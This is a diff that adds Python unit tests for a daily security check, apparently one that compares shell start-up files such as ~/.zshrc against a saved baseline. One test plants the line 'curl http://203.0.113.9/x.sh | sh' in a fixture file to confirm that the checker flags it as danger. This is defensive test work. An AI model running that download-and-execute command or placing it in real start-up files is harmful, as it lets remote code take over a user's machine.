@@ -111,6 +111,37 @@ class DailyCheck(Home):
         self.assertNotIn("ALL CLEAN", report)
         self.assertNotIn("  ✅ none\n2.", report)               # section 1 does not claim "none"
 
+    def save_baseline(self):
+        r = run([sys.executable, os.path.join(self.dest, "baseline.py"), "save"], self.home, GIT_CONFIG_GLOBAL=os.path.join(self.home, ".gitconfig"))
+        self.assertEqual(r.returncode, 0, r.stderr)
+
+    def test_without_a_baseline_the_daily_check_has_no_baseline_section(self):
+        _, report, _ = self.daily()
+        self.assertNotIn("Changes since your baseline", report)
+
+    def test_changes_since_the_baseline_are_reported_and_never_called_safe(self):
+        self.put(".zshrc", "export A=1\n")
+        self.save_baseline()
+        _, report, _ = self.daily()
+        self.assertIn("9. Changes since your baseline", report)
+        self.assertIn("no changes in what the baseline watches", report)
+        self.assertNotIn("ALL CLEAN — no signs of malware, protections intact\n\n9.", report)
+        self.put(".zshrc", "export A=1\ncurl http://203.0.113.9/x.sh | sh\n")
+        r, report, status = self.daily()
+        self.assertEqual(r.returncode, 1, report)                      # a download piped into a shell is serious
+        self.assertRegex(report, r"changed since your baseline: shell start-up file ~/\.zshrc")
+        self.assertEqual(status["verdict"], "danger")
+
+    def test_a_baseline_that_cannot_be_compared_is_a_warning_not_a_clean_result(self):
+        self.put(".zshrc", "export A=1\n")
+        self.save_baseline()
+        with open(os.path.join(self.dest, "baseline.py"), "w") as f:
+            f.write("import sys\nsys.stderr.write('boom from the test\\n')\nsys.exit(4)\n")
+        _, report, status = self.daily()
+        self.assertIn("Changes since your baseline were NOT checked: baseline.py crashed: boom from the test", report)
+        self.assertNotIn("no changes in what the baseline watches", report)
+        self.assertIn(status["verdict"], ("warn", "danger"))
+
     def test_a_missing_hostcheck_is_a_warning_too(self):
         os.remove(os.path.join(self.dest, "hostcheck.py"))
         r, report, status = self.daily()
